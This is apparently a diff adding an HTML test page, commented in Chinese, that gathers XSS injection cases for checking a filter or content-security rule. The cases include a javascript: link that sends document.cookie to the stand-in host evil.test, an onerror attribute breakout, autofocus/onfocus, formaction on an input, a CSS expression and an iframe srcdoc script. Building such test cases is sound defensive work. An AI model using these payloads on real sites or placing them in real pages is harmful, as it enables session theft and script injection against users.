@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <title>用户主页</title>
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src 'self'; style-src 'self' 'unsafe-inline'">
+    <meta name="description" content="用户个人主页">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+</head>
+<body>
+    <h1>用户资料</h1>
+
+    <!-- 
+        后端模板渲染（伪代码）：
+        <a href="{{ user.website }}">访问我的网站</a>
+        <img src="{{ user.avatar }}" alt="头像">
+        <div title="{{ user.bio }}">简介</div>
+
+        攻击者控制的 user 对象：
+        {
+            "website": "javascript:fetch('https://evil.test/steal?c='+document.cookie)",
+            "avatar": "x\" onerror=\"alert(1)",
+            "bio": "正常简介"
+        }
+    -->
+
+    <!-- 场景1：href 中的 javascript:（后端没过滤） -->
+    <a href="javascript:fetch('https://evil.test/steal?c='+document.cookie)">
+        访问我的网站
+    </a>
+
+    <!-- 场景2：src 属性注入（引号闭合绕过） -->
+    <!-- 后端输出：<img src="x" onerror="alert(1)"> -->
+    <img src="x" onerror="alert(1)" alt="头像">
+
+    <!-- 场景3：autofocus + onfocus（不需要用户交互） -->
+    <input type="text" value="欢迎" autofocus onfocus="alert('autofocus xss')">
+
+    <!-- 
+        场景4：最隐蔽的——formaction 在 input 上
+        <input type="submit" formaction="javascript:alert(1)" value="提交">
+        注意：formaction 不仅可以放在 button 上，还可以放在 input[type=submit] 上
+        很多过滤器只检查 button，不检查 input
+    -->
+    <form action="/submit">
+        <input type="submit" formaction="javascript:alert('input-formaction')" value="提交">
+    </form>
+
+    <!-- 
+        场景5：CSS 属性中的 expression（IE 遗留，但规则应覆盖）
+        <div style="width:expression(alert(1))">
+    -->
+    <div style="width:expression(alert('ie-expression'))">
+        兼容性测试
+    </div>
+
+    <!-- 
+        场景6：srcdoc（iframe 的 HTML 注入）
+        <iframe srcdoc="<script>alert(1)</script>"></iframe>
+        CSP 对 srcdoc 的处理因浏览器而异
+    -->
+    <iframe srcdoc="<script>alert('srcdoc-xss')</script>"></iframe>
+
+</body>
+</html>
